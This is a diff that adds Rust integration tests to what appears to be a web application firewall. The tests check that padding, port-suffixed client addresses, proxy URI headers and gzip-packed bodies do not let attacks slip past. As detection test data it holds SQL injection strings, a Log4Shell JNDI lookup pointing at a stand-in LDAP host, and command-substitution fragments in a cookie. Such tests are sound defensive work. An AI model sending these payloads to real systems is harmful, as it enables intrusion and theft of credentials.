@@ -589,6 +589,61 @@ async fn a_check_refuses_a_path_that_it_cannot_normalise_but_the_backend_resolve
     }
 }
 
+/// Everything behind the first 8 KiB of a query used to be passed on unread.
+#[tokio::test]
+async fn a_long_parameter_does_not_hide_the_ones_behind_it() {
+    for (traps, attack) in [(false, "id=1'+or+1=1--+"), (true, "u=$%7Bjndi:ldap://e.example/a%7D")] {
+        let haldir = Haldir::start(|c| c.policy.http.exploit_traps = traps).await;
+        for pad in [9_000, 60_000] {
+            let uri = format!("/search?pad={}&{attack}", "a".repeat(pad));
+            let ip = next_ip();
+            haldir.inline(&ip, &uri, &[]).await;
+            assert_eq!(haldir.targets(), Vec::<String>::new(), "inline {pad} {attack}");
+            assert_ne!(haldir.verdict(&ip), BanVerdict::Allow, "inline {pad} {attack}");
+            for name in ["X-Original-URI", "X-Forwarded-Uri"] {
+                let ip = next_ip();
+                assert_eq!(haldir.check(&ip, &[format!("{name}: {uri}").as_bytes()]).await, 403, "{name} {pad} {attack}");
+                assert_ne!(haldir.verdict(&ip), BanVerdict::Allow, "{name} {pad} {attack}");
+            }
+            let clean = format!("/search?pad={}&id=1", "a".repeat(pad));
+            assert_eq!(status(&haldir.inline(&next_ip(), &clean, &[]).await), 200, "inline {pad}");
+            assert_eq!(haldir.targets(), [format!("GET {clean}")], "inline {pad}");
+            haldir.seen.lock().expect("lock").clear();
+            assert_eq!(haldir.check(&next_ip(), &[format!("X-Original-URI: {clean}").as_bytes()]).await, 200, "{pad}");
+        }
+    }
+}
+
+/// A proxy can ask about a longer address than the inline listener accepts. What nobody read is not
+/// clean, but it is no proof of an attack either.
+#[tokio::test]
+async fn a_check_refuses_an_address_that_it_cannot_read_to_the_end() {
+    let uri = format!("X-Original-URI: /search?pad={}&id=1'+or+1=1--+", "a".repeat(70_000));
+    let refused = |edit: fn(&mut HttpServerConfig)| {
+        let uri = uri.clone();
+        async move {
+            let (haldir, ip) = (Haldir::start(edit).await, next_ip());
+            let answer = haldir.check(&ip, &[uri.as_bytes()]).await;
+            assert_eq!(haldir.verdict(&ip), BanVerdict::Allow);
+            answer
+        }
+    };
+    assert_eq!(refused(|_| {}).await, 400);
+    assert_eq!(refused(|c| c.policy.waf.enabled = false).await, 400, "the traps would have read it");
+    assert_eq!(refused(|c| c.policy.http.exploit_traps = false).await, 400);
+    // Nothing is refused where nothing would be blocked.
+    assert_eq!(refused(|c| c.policy.shadow_mode = true).await, 200);
+    assert_eq!(refused(|c| {
+        c.policy.http.exploit_traps = false;
+        c.policy.waf.mode = WafMode::Detect;
+    }).await, 200);
+    assert_eq!(refused(|c| {
+        c.policy.http.exploit_traps = false;
+        c.policy.waf.enabled = false;
+    }).await, 200);
+    assert_eq!(refused(|c| c.policy.allowlist_cidrs = vec!["198.51.100.0/24".parse().expect("cidr")]).await, 200);
+}
+
 /// Bytes an attacker may add to a value: nothing, Latin-1, UTF-8 and a byte valid in neither.
 const TAILS: [&[u8]; 4] = [b"", b"\xE9", b"\xC3\xA9", b"\xFF"];
 
@@ -765,6 +820,40 @@ async fn a_check_with_too_many_different_uris_is_refused() {
     assert_eq!(haldir.check(&next_ip(), &[headers[0]; 40]).await, 200, "copies of one URI are one URI");
 }
 
+/// A visitor behind a proxy that passes on one of the two URI headers can name nine URIs. All of them
+/// are read, but the headers are the same for each, and reading 60 KB of cookies takes milliseconds.
+#[tokio::test]
+async fn many_uris_do_not_multiply_the_cost_of_the_headers() {
+    let haldir = Haldir::start(|c| c.policy.waf.exclude_paths = vec!["/excluded".to_owned()]).await;
+    let without_waf = Haldir::start(|c| c.policy.waf.enabled = false).await;
+    let cookie = format!("Cookie: a={}", "$( %252525 ".repeat(5_400));
+    let uris: Vec<String> = (0..8).map(|n| format!("X-Forwarded-Uri: /b{n}")).collect();
+    let mut two = vec!["X-Original-URI: /a".as_bytes(), cookie.as_bytes()];
+    let mut nine = two.clone();
+    nine.extend(uris.iter().map(String::as_bytes));
+    two.extend([uris[0].as_bytes(); 8]);
+    let mut best = [Duration::MAX; 4];
+    for _ in 0..9 {
+        let runs = [(&haldir, &two), (&without_waf, &two), (&haldir, &nine), (&without_waf, &nine)];
+        for ((server, headers), best) in runs.into_iter().zip(&mut best) {
+            let start = std::time::Instant::now();
+            assert_eq!(server.check(&matrix_ip(), headers).await, 200);
+            *best = start.elapsed().min(*best);
+        }
+    }
+    // The part of the WAF alone. If it reads the headers for each URI, nine cost 4.5 times as much as two.
+    let (for_two, for_nine) = (best[0].saturating_sub(best[1]), best[2].saturating_sub(best[3]));
+    assert!(for_nine < for_two * 2, "nine URIs cost {for_nine:?}, two cost {for_two:?}: {best:?}");
+
+    // An excluded path among them does not count as having read the headers.
+    let attack = format!("Cookie: {SQLI}");
+    for (first, second) in [("/excluded/a", "/shop"), ("/shop", "/excluded/a")] {
+        let (first, second) = (format!("X-Original-URI: {first}"), format!("X-Forwarded-Uri: {second}"));
+        let headers = [first.as_bytes(), second.as_bytes(), attack.as_bytes()];
+        assert_eq!(haldir.check(&next_ip(), &headers).await, 403, "{first}, {second}");
+    }
+}
+
 async fn next_event(sentinel: &mut UnixStream) -> SentinelEventFrame {
     let mut buf = [0u8; EVENT_FRAME_LEN];
     tokio::time::timeout(Duration::from_secs(3), sentinel.read_exact(&mut buf))
@@ -820,4 +909,73 @@ async fn sentinel_features_do_not_depend_on_encoding_or_http_version() {
     let h2_features = next_event(&mut sentinel).await.static_features;
     assert_eq!(h2_features[REFERER_SAME_ORIGIN], 256, "the host is in :authority");
     assert_eq!(h2_features[HEADER_COUNT], ascii[HEADER_COUNT], "one cookie header, however it is split");
+}
+
+/// Azure Application Gateway writes `ip:port`, and an AWS ALB can be told to.
+#[tokio::test]
+async fn an_address_with_a_port_in_x_forwarded_for_is_the_visitor_not_the_proxy() {
+    let attack = "/s?q=1%27+UNION+SELECT+user,password+FROM+users--";
+    for (attacker, address, visitor) in [
+        ("203.0.113.9:50123", "203.0.113.9", "203.0.113.10:40001"),
+        ("[2001:db8:1::9]:50123", "2001:db8:1::9", "[2001:db8:2::1]:40001"),
+        // A second trusted proxy stands between the gateway and Haldir.
+        ("203.0.113.11:50123, 127.0.0.9", "203.0.113.11", "203.0.113.12:40001, 127.0.0.9"),
+    ] {
+        let haldir = Haldir::start(|_| {}).await;
+        assert_eq!(status(&haldir.inline(attacker, attack, &[]).await), 403);
+        for proxy in ["127.0.0.1", "127.0.0.9"] {
+            assert_eq!(haldir.verdict(proxy), BanVerdict::Allow, "the proxy was banned");
+        }
+        assert_eq!(haldir.verdict(address), BanVerdict::Drop);
+        let answer = haldir.inline(visitor, "/shop", &[]).await;
+        assert_eq!(status(&answer), 200, "another visitor is blocked: {answer}");
+        assert_eq!(haldir.check(visitor, &[b"X-Forwarded-Uri: /shop"]).await, 200);
+        assert_eq!(haldir.check(attacker, &[b"X-Forwarded-Uri: /shop"]).await, 403);
+    }
+}
+
+/// The other two headers with which a proxy can name the visitor. The app gets the bare address.
+#[tokio::test]
+async fn an_address_with_a_port_is_read_in_the_other_client_headers_too() {
+    let haldir = Haldir::start(|_| {}).await;
+    for header in [&b"X-Real-IP: 203.0.113.9:50123"[..], b"X-Haldir-Client-IP: 203.0.113.9:50123"] {
+        assert_eq!(status(&haldir.inline("", "/shop", &[header]).await), 200);
+        assert_eq!(haldir.header_values("x-forwarded-for"), [b"203.0.113.9".to_vec()], "{}", show(header));
+    }
+}
+
+/// Express and NestJS unpack `Content-Encoding: gzip`, so the WAF has to do it as well.
+#[tokio::test]
+async fn a_packed_body_is_inspected_and_passed_on_as_it_came() {
+    // `{"q":"' UNION SELECT password FROM users-- -"}`
+    const ATTACK: [u8; 66] = [
+        0x1f, 0x8b, 0x08, 0x00, 0x00, 0x00, 0x00, 0x00, 0x02, 0xff, 0xab, 0x56, 0x2a, 0x54, 0xb2, 0x52,
+        0x52, 0x57, 0x08, 0xf5, 0xf3, 0xf4, 0xf7, 0x53, 0x08, 0x76, 0xf5, 0x71, 0x75, 0x0e, 0x51, 0x28,
+        0x48, 0x2c, 0x2e, 0x2e, 0xcf, 0x2f, 0x4a, 0x51, 0x70, 0x0b, 0xf2, 0xf7, 0x55, 0x28, 0x2d, 0x4e,
+        0x2d, 0x2a, 0xd6, 0xd5, 0x55, 0xd0, 0x55, 0xaa, 0x05, 0x00, 0x8a, 0x24, 0xdb, 0xba, 0x2e, 0x00,
+        0x00, 0x00,
+    ];
+    // `{"q":"red shoes, size 42"}`
+    const CLEAN: [u8; 46] = [
+        0x1f, 0x8b, 0x08, 0x00, 0x00, 0x00, 0x00, 0x00, 0x02, 0xff, 0xab, 0x56, 0x2a, 0x54, 0xb2, 0x52,
+        0x2a, 0x4a, 0x4d, 0x51, 0x28, 0xce, 0xc8, 0x4f, 0x2d, 0xd6, 0x51, 0x28, 0xce, 0xac, 0x4a, 0x55,
+        0x30, 0x31, 0x52, 0xaa, 0x05, 0x00, 0xf8, 0xa1, 0x44, 0x73, 0x1a, 0x00, 0x00, 0x00,
+    ];
+    let haldir = Haldir::start(|_| {}).await;
+    let post = async |ip: &str, body: &[u8]| {
+        let length = format!("Content-Length: {}", body.len());
+        let headers: [&[u8]; 3] = [b"Content-Type: application/json", b"Content-Encoding: gzip", length.as_bytes()];
+        let raw = [raw_request("POST /api/search HTTP/1.1", ip, &headers).as_slice(), body].concat();
+        status(&send(haldir.proxy, &raw).await)
+    };
+    let ip = next_ip();
+    assert_eq!(post(&ip, &ATTACK).await, 403);
+    assert_eq!(haldir.targets(), Vec::<String>::new());
+    assert_ne!(haldir.verdict(&ip), BanVerdict::Allow);
+
+    let ip = next_ip();
+    assert_eq!(post(&ip, &CLEAN).await, 200);
+    assert_eq!(haldir.verdict(&ip), BanVerdict::Allow);
+    assert_eq!(haldir.seen.lock().expect("lock").first().map(|s| s.body.to_vec()), Some(CLEAN.to_vec()));
+    assert_eq!(haldir.header_values("content-encoding"), [b"gzip".to_vec()]);
 }
